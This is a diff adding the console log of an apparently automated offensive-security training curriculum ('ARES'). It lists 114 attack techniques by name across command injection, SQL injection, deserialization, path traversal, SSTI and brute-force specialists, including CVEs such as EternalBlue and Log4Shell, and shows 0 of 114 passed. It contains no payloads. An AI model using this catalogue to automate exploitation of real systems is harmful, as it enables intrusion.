+    Training brute.http.basic: HTTP Basic auth brute...
+    [91m  ✗ brute.http.basic: TRAINING (0/0)[0m
+    Training brute.http.form: HTTP form brute...
+    [91m  ✗ brute.http.form: TRAINING (0/0)[0m
+    Training brute.spray.password: Password spray...
+    [91m  ✗ brute.spray.password: TRAINING (0/0)[0m
+    Training svc.redis.unauth: Redis unauthenticated RCE...
+    [91m  ✗ svc.redis.unauth: TRAINING (0/0)[0m
+    Training brute.hash.crack: Hash cracking...
+    [91m  ✗ brute.hash.crack: TRAINING (0/0)[0m
+    Training cve.heartbleed: Heartbleed...
+    [91m  ✗ cve.heartbleed: TRAINING (0/0)[0m
+    Training svc.smb.eternalblue: EternalBlue SMB RCE...
+    [91m  ✗ svc.smb.eternalblue: TRAINING (0/0)[0m
+    Training brute.token.predict: Token prediction...
+    [91m  ✗ brute.token.predict: TRAINING (0/0)[0m
+    Training svc.redis.lua: Redis Lua sandbox escape...
+    [91m  ✗ svc.redis.lua: TRAINING (0/0)[0m
+    Training svc.docker.escape: Docker container escape...
+    [91m  ✗ svc.docker.escape: TRAINING (0/0)[0m
+    Training svc.ssh.regresshion: OpenSSH regreSSHion...
+    [91m  ✗ svc.ssh.regresshion: TRAINING (0/0)[0m
+
+  [96m▶ CMDI SPECIALIST (37 techniques)[0m
+  ───────────────────────────────────────────────────────
+    Training cmdi.sep.ampersand: Ampersand separator...
+    [91m  ✗ cmdi.sep.ampersand: TRAINING (0/4)[0m
+    Training cmdi.sep.pipe: Pipe separator...
+    [91m  ✗ cmdi.sep.pipe: TRAINING (0/6)[0m
+    Training cmdi.sep.semicolon: Semicolon separator...
+    [91m  ✗ cmdi.sep.semicolon: TRAINING (0/7)[0m
+    Training cmdi.sub.backtick: Backtick substitution...
+    [91m  ✗ cmdi.sub.backtick: TRAINING (0/5)[0m
+    Training cmdi.sub.dollar_paren: Dollar-paren substitution...
+    [91m  ✗ cmdi.sub.dollar_paren: TRAINING (0/6)[0m
+    Training cmdi.blind.sleep: Sleep-based blind...
+    [91m  ✗ cmdi.blind.sleep: TRAINING (0/6)[0m
+    Training cmdi.concat.backslash: Backslash concatenation...
+    [91m  ✗ cmdi.concat.backslash: TRAINING (0/3)[0m
+    Training cmdi.concat.quote: Quote concatenation...
+    [91m  ✗ cmdi.concat.quote: TRAINING (0/4)[0m
+    Training cmdi.encode.url: URL encoding bypass...
+    [91m  ✗ cmdi.encode.url: TRAINING (0/2)[0m
+    Training cmdi.sep.newline: Newline injection...
+    [91m  ✗ cmdi.sep.newline: TRAINING (0/9)[0m
+    Training cmdi.sub.dollar_brace: Dollar-brace expansion...
+    [91m  ✗ cmdi.sub.dollar_brace: TRAINING (0/3)[0m
+    Training cmdi.win.cmd: Windows CMD injection...
+    [91m  ✗ cmdi.win.cmd: TRAINING (0/6)[0m
+    Training cve.shellshock: Shellshock...
+    [91m  ✗ cve.shellshock: TRAINING (0/2)[0m
+    Training cmdi.blind.dns: DNS-based blind...
+    [91m  ✗ cmdi.blind.dns: TRAINING (0/4)[0m
+    Training cmdi.concat.var: Variable concatenation...
+    [91m  ✗ cmdi.concat.var: TRAINING (0/2)[0m
+    Training cmdi.encode.base64: Base64 wrapping...
+    [91m  ✗ cmdi.encode.base64: TRAINING (0/3)[0m
+    Training cmdi.encode.double_url: Double URL encoding...
+    [91m  ✗ cmdi.encode.double_url: TRAINING (0/2)[0m
+    Training cmdi.encode.hex: Hex encoding...
+    [91m  ✗ cmdi.encode.hex: TRAINING (0/2)[0m
+    Training cmdi.encode.octal: Octal encoding...
+    [91m  ✗ cmdi.encode.octal: TRAINING (0/2)[0m
+    Training cmdi.glob.brace: Brace expansion...
+    [91m  ✗ cmdi.glob.brace: TRAINING (0/3)[0m
+    Training cmdi.glob.char_class: Character class...
+    [91m  ✗ cmdi.glob.char_class: TRAINING (0/2)[0m
+    Training cmdi.glob.wildcard: Wildcard globbing...
+    [91m  ✗ cmdi.glob.wildcard: TRAINING (0/5)[0m
+    Training cmdi.ifs.space: IFS space bypass...
+    [91m  ✗ cmdi.ifs.space: TRAINING (0/5)[0m
+    Training cmdi.ifs.tab: IFS tab bypass...
+    [91m  ✗ cmdi.ifs.tab: TRAINING (0/2)[0m
+    Training cmdi.win.powershell: PowerShell injection...
+    [91m  ✗ cmdi.win.powershell: TRAINING (0/3)[0m
+    Training cmdi.wrap.perl: Perl wrapper...
+    [91m  ✗ cmdi.wrap.perl: TRAINING (0/2)[0m
+    Training cmdi.wrap.php: PHP wrapper...
+    [91m  ✗ cmdi.wrap.php: TRAINING (0/2)[0m
+    Training cmdi.wrap.python: Python wrapper...
+    [91m  ✗ cmdi.wrap.python: TRAINING (0/3)[0m
+    Training cmdi.wrap.ruby: Ruby wrapper...
+    [91m  ✗ cmdi.wrap.ruby: TRAINING (0/2)[0m
+    Training cve.log4shell: Log4Shell...
+    [91m  ✗ cve.log4shell: TRAINING (0/3)[0m
+    Training cve.php_cgi: PHP CGI Argument Injection...
+    [91m  ✗ cve.php_cgi: TRAINING (0/2)[0m
+    Training cve.polkit: Polkit pkexec...
+    [91m  ✗ cve.polkit: TRAINING (0/0)[0m
+    Training cmdi.wrap.awk: AWK wrapper...
+    [91m  ✗ cmdi.wrap.awk: TRAINING (0/1)[0m
+    Training cmdi.wrap.find: Find -exec wrapper...
+    [91m  ✗ cmdi.wrap.find: TRAINING (0/2)[0m
+    Training cve.dirty_pipe: Dirty Pipe...
+    [91m  ✗ cve.dirty_pipe: TRAINING (0/0)[0m
+    Training cve.spring4shell: Spring4Shell...
+    [91m  ✗ cve.spring4shell: TRAINING (0/1)[0m
+    Training cve.sudo_baron: Sudo Baron Samedit...
+    [91m  ✗ cve.sudo_baron: TRAINING (0/0)[0m
+
+  [96m▶ DESER SPECIALIST (8 techniques)[0m
+  ───────────────────────────────────────────────────────
+    Training deser.php.basic: PHP unserialize...
+    [91m  ✗ deser.php.basic: TRAINING (0/2)[0m
+    Training deser.node.prototype: Node.js Prototype Pollution...
+    [91m  ✗ deser.node.prototype: TRAINING (0/2)[0m
+    Training deser.python.pickle: Python Pickle RCE...
+    [91m  ✗ deser.python.pickle: TRAINING (0/2)[0m
+    Training deser.python.yaml: Python YAML RCE...
+    [91m  ✗ deser.python.yaml: TRAINING (0/2)[0m
+    Training deser.dotnet.binary: .NET BinaryFormatter...
+    [91m  ✗ deser.dotnet.binary: TRAINING (0/0)[0m
+    Training deser.java.commons: Java Commons Collections...
+    [91m  ✗ deser.java.commons: TRAINING (0/0)[0m
+    Training deser.java.spring: Spring Framework deser...
+    [91m  ✗ deser.java.spring: TRAINING (0/0)[0m
+    Training deser.php.phar: PHP Phar deserialization...
+    [91m  ✗ deser.php.phar: TRAINING (0/1)[0m
+
+  [96m▶ PATH SPECIALIST (17 techniques)[0m
+  ───────────────────────────────────────────────────────
+    Training path.traverse.basic: Basic directory traversal...
+    [91m  ✗ path.traverse.basic: TRAINING (0/8)[0m
+    Training cve.apache_traversal: Apache Path Traversal RCE...
+    [91m  ✗ cve.apache_traversal: TRAINING (0/2)[0m
+    Training path.php.filter: PHP filter wrapper...
+    [91m  ✗ path.php.filter: TRAINING (0/3)[0m
+    Training path.traverse.null_byte: Null byte truncation...
+    [91m  ✗ path.traverse.null_byte: TRAINING (0/2)[0m
+    Training path.win.traversal: Windows path traversal...
+    [91m  ✗ path.win.traversal: TRAINING (0/3)[0m
+    Training path.php.data: PHP data wrapper...
+    [91m  ✗ path.php.data: TRAINING (0/2)[0m
+    Training path.php.expect: PHP expect wrapper...
+    [91m  ✗ path.php.expect: TRAINING (0/2)[0m
+    Training path.php.input: PHP input wrapper...
+    [91m  ✗ path.php.input: TRAINING (0/1)[0m
+    Training path.proc.environ: Proc environ...
+    [91m  ✗ path.proc.environ: TRAINING (0/2)[0m
+    Training path.traverse.double_encode: Double URL encoding...
+    [91m  ✗ path.traverse.double_encode: TRAINING (0/2)[0m
+    Training path.traverse.unicode: Unicode encoding...
+    [91m  ✗ path.traverse.unicode: TRAINING (0/3)[0m
+    Training path.log.apache_access: Apache access log poisoning...
+    [91m  ✗ path.log.apache_access: TRAINING (0/2)[0m
+    Training path.log.mail: Mail log poisoning...
+    [91m  ✗ path.log.mail: TRAINING (0/2)[0m
+    Training path.log.ssh: SSH auth log poisoning...
+    [91m  ✗ path.log.ssh: TRAINING (0/2)[0m
+    Training path.php.phar: Phar deserialization...
+    [91m  ✗ path.php.phar: TRAINING (0/2)[0m
+    Training path.php.zip: Zip wrapper...
+    [91m  ✗ path.php.zip: TRAINING (0/1)[0m
+    Training path.proc.fd: Proc file descriptors...
+    [91m  ✗ path.proc.fd: TRAINING (0/3)[0m
+
+  [96m▶ SQLI SPECIALIST (18 techniques)[0m
+  ───────────────────────────────────────────────────────
+    Training sqli.error.union: UNION-based extraction...
+    [91m  ✗ sqli.error.union: TRAINING (0/8)[0m
+    Training svc.mysql.outfile: MySQL INTO OUTFILE...
+    [91m  ✗ svc.mysql.outfile: TRAINING (0/0)[0m
+    Training sqli.blind.boolean: Boolean-based blind...
+    [91m  ✗ sqli.blind.boolean: TRAINING (0/4)[0m
+    Training sqli.blind.time_mssql: MSSQL time-based blind...
+    [91m  ✗ sqli.blind.time_mssql: TRAINING (0/2)[0m
+    Training sqli.blind.time_mysql: MySQL time-based blind...
+    [91m  ✗ sqli.blind.time_mysql: TRAINING (0/3)[0m
+    Training sqli.blind.time_postgres: PostgreSQL time-based blind...
+    [91m  ✗ sqli.blind.time_postgres: TRAINING (0/2)[0m
+    Training sqli.error.convert: MSSQL CONVERT error...
+    [91m  ✗ sqli.error.convert: TRAINING (0/2)[0m
+    Training sqli.error.extractvalue: ExtractValue error...
+    [91m  ✗ sqli.error.extractvalue: TRAINING (0/2)[0m
+    Training sqli.error.updatexml: UpdateXML error...
+    [91m  ✗ sqli.error.updatexml: TRAINING (0/1)[0m
+    Training sqli.nosql.mongo: MongoDB injection...
+    [91m  ✗ sqli.nosql.mongo: TRAINING (0/4)[0m
+    Training sqli.rce.load_file: MySQL LOAD_FILE...
+    [91m  ✗ sqli.rce.load_file: TRAINING (0/2)[0m
+    Training sqli.stacked.basic: Stacked query execution...
+    [91m  ✗ sqli.stacked.basic: TRAINING (0/3)[0m
+    Training svc.postgres.copy: PostgreSQL COPY PROGRAM...
+    [91m  ✗ svc.postgres.copy: TRAINING (0/0)[0m
+    Training sqli.orm.hibernate: Hibernate HQL injection...
+    [91m  ✗ sqli.orm.hibernate: TRAINING (0/2)[0m
+    Training sqli.rce.copy_program: PostgreSQL COPY PROGRAM...
+    [91m  ✗ sqli.rce.copy_program: TRAINING (0/2)[0m
+    Training sqli.rce.outfile: MySQL INTO OUTFILE...
+    [91m  ✗ sqli.rce.outfile: TRAINING (0/1)[0m
+    Training sqli.rce.xp_cmdshell: MSSQL xp_cmdshell...
+    [91m  ✗ sqli.rce.xp_cmdshell: TRAINING (0/2)[0m
+    Training svc.mysql.udf: MySQL UDF RCE...
+    [91m  ✗ svc.mysql.udf: TRAINING (0/0)[0m
+
+  [96m▶ SSTI SPECIALIST (8 techniques)[0m
+  ───────────────────────────────────────────────────────
+    Training ssti.detect.math: Math probe...
+    [91m  ✗ ssti.detect.math: TRAINING (0/6)[0m
+    Training ssti.erb.rce: ERB RCE...
+    [91m  ✗ ssti.erb.rce: TRAINING (0/3)[0m
+    Training ssti.freemarker.rce: Freemarker RCE...
+    [91m  ✗ ssti.freemarker.rce: TRAINING (0/2)[0m
+    Training ssti.jinja2.rce: Jinja2 RCE...
+    [91m  ✗ ssti.jinja2.rce: TRAINING (0/5)[0m
+    Training ssti.mako.rce: Mako RCE...
+    [91m  ✗ ssti.mako.rce: TRAINING (0/2)[0m
+    Training ssti.twig.rce: Twig RCE...
+    [91m  ✗ ssti.twig.rce: TRAINING (0/3)[0m
+    Training ssti.velocity.rce: Velocity RCE...
+    [91m  ✗ ssti.velocity.rce: TRAINING (0/1)[0m
+    Training ssti.handlebars.rce: Handlebars RCE...
+    [91m  ✗ ssti.handlebars.rce: TRAINING (0/1)[0m
+
+[91m=================================================================[0m
+[97m  SESSION COMPLETE[0m
+[91m=================================================================[0m
+  Duration: 9.4 minutes
+  This session: 0 passed, 114 failed
+  Overall: 0/114 techniques passed
+[91m=================================================================[0m
+
+
+==========================================
+  OVERNIGHT TRAINING COMPLETE
+  Finished: Thu Apr  2 21:44:34 PDT 2026
+==========================================
+
+[91m=================================================================[0m
+[97m  ARES CURRICULUM STATUS[0m
+[91m=================================================================[0m
+  Total techniques: 114
+  Total payloads:   260
+  Total CVEs:       29
+
+  Per specialist:
+    auth  : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/ 12 (  0.0%) [0 mastered]
+    brute : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/ 14 (  0.0%) [0 mastered]
+    cmdi  : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/ 37 (  0.0%) [0 mastered]
+    deser : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/  8 (  0.0%) [0 mastered]
+    path  : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/ 17 (  0.0%) [0 mastered]
+    sqli  : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/ 18 (  0.0%) [0 mastered]
+    ssti  : [92m[90m░░░░░░░░░░░░░░░░░░░░░░░░░░░░░░[0m   0/  8 (  0.0%) [0 mastered]
+
+  Overall: 0/114 passed, 0 mastered
+  Last updated: 2026-04-02 21:44:34
+[91m=================================================================[0m
+
+
+  Log saved to: data/overnight_20260402_203451.log
+  View results: python3 scripts/run_curriculum.py --status
